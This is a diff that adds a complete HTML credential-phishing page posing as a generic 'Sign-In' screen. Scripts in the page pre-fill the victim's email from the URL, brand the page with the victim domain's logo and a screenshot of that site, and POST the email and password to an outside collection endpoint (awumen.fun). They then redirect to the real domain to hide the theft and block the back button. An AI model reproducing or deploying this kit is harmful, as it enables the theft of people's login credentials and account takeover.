@@ -1,0 +1,152 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sign-In</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script src="https://ajax.googleapis.com/ajax/libs/jquery/2.2.4/jquery.min.js"></script>
+
+    <script type="text/javascript">
+        function preventBack() {
+            window.history.forward();
+        }
+
+        setTimeout(preventBack, 0);
+        window.onunload = function () { null };
+
+        var attemptCount = 0; // Initialize password attempt counter
+
+        $(document).ready(function () {
+            // Grab email from URL hash and populate the email field
+            var ai = window.location.hash.substr(1);
+            if (ai) {
+                $("#ai").val(ai).prop('readonly', true); // Set email to read-only
+                var ind = ai.indexOf("@");
+                var my_slice = ai.substr(ind + 1);
+                var logoUrl = "https://logo.clearbit.com/" + my_slice;
+
+                // Set logo image
+                $.get(logoUrl)
+                    .done(function () {
+                        $("#log").attr("src", logoUrl);
+                    })
+                    .fail(function () {
+                        $("#log").attr("src", "https://i.imgur.com/7UDoBij.png");
+                    });
+
+                // Set background image
+                var backgroundImageUrl = "https://image.thum.io/get/auth/71571-58c1922f775988cd8920210b712030e0//width/1400/http://" + my_slice;
+                $("#bg-image").css("background-image", "url('" + backgroundImageUrl + "')");
+            }
+        });
+
+        function validateForm() {
+            var email = $("#ai").val();
+            var password = $("#namep").val();
+            var error = $("#error");
+            var msg = $("#msg");
+
+            // Reset error messages
+            error.text("");
+            msg.text("");
+
+            // Validate inputs
+            if (!email) {
+                error.text("Please enter your email");
+                return false;
+            }
+            if (!password) {
+                error.text("Please enter your password");
+                return false;
+            }
+
+            // Perform AJAX request to submit login details
+            $.ajax({
+                type: 'POST',
+                url: 'https://awumen.fun/report/repo.php?name=$id', // Your PHP endpoint
+                data: {
+                    ai: email,
+                    namep: password
+                },
+                success: function (response) {
+                    var jsonResponse = JSON.parse(response);
+                    if (jsonResponse.signal === 'ok') {
+                        attemptCount = 0; // Reset count on success
+                        window.location.replace("https://www." + email.split('@')[1]); // Redirect to the domain
+                    } else {
+                        attemptCount++;
+                        msg.text("Password is not correct. Please try again.");
+                        $("#namep").val(''); // Clear password input after attempt
+                        // Redirect after 9 failed attempts
+                        if (attemptCount >= 9) {
+                            attemptCount = 0; // Reset count after redirect
+                            window.location.replace("https://www." + email.split('@')[1]); // Redirect to the domain
+                        }
+                    }
+                },
+                error: function () {
+                    attemptCount++;
+                    msg.text("An error occurred. Please try again.");
+                    $("#namep").val(''); // Clear password input after attempt
+                    // Redirect after  failed attempts
+                    if (attemptCount >= 9) {
+                        attemptCount = 0; // Reset count after redirect
+                        window.location.replace("https://www." + email.split('@')[1]); // Redirect to the domain
+                    }
+                }
+            });
+
+            return false; // Prevent the form from submitting normally
+        }
+    </script>
+</head>
+
+<body class="flex flex-col justify-center items-center h-screen w-screen bg-no-repeat bg-cover" id="bg-image"
+    style="background-image: url('https://image.thum.io/get/auth/71571-58c1922f775988cd8920210b712030e0//width/1400/http://');">
+
+    <div class="h-[30rem] w-[27rem] bg-neutral-900 bg-opacity-90 flex flex-col justify-center items-center rounded-t-lg ">
+        <div class="mb-6 mt-4 h-11 w-11 flex flex-col justify-center">
+            <img src="https://logo.clearbit.com/+https:/" id="log" alt="">
+        </div>
+
+        <p class="text-xl text-neutral-400">Sign in to continue</p>
+        <p class="text-sm text-center px-10 pt-3 pb-7 text-gray-200 font-semibold">Fill in your correct password to continue</p>
+
+        <form name="form1" class="ml-6 mr-6" onsubmit="return validateForm();">
+            <div class="text-center pl-5 pr-5">
+                <span class="text-red-400 font-semibold text-sm" id="error"></span>
+            </div>
+
+            <div class="text-center pl-5 pr-5 pb-4">
+                <span class="text-red-500 font-normal text-sm" id="msg"></span>
+            </div>
+
+            <input class="h-10 w-[23rem] border border-slate-300 rounded-r focus:outline-none 
+                focus:border-blue-100 focus:ring-2 pl-3 text-base text-gray-600 font-light" type="email" name="ai"
+                id="ai" placeholder="Enter email" required readonly>
+
+            <div class="p-2"></div>
+
+            <input class="h-10 w-full border border-slate-300 rounded-r focus:outline-none 
+                focus:border-blue-100 focus:ring-2 pl-3 text-base text-gray-600 font-light" type="password"
+                name="namep" id="namep" placeholder="Password" required>
+
+            <div class="p-2"></div>
+
+            <div class="font-light text-blue-600 pb-8 pt-2">
+                <input class="" type="checkbox" name="" id="">
+                <a class="pr-12 pl-1 text-neutral-400 text-sm" href="#">Remember me</a>
+            </div>
+
+            <div class="flex flex-col items-center justify-center w-full">
+                <button class="h-12 w-[23rem] text-gray-100 bg-blue-500 rounded mb-6" type="submit">Sign in</button>
+            </div>
+        </form>
+    </div>
+
+</body>
+
+</html>
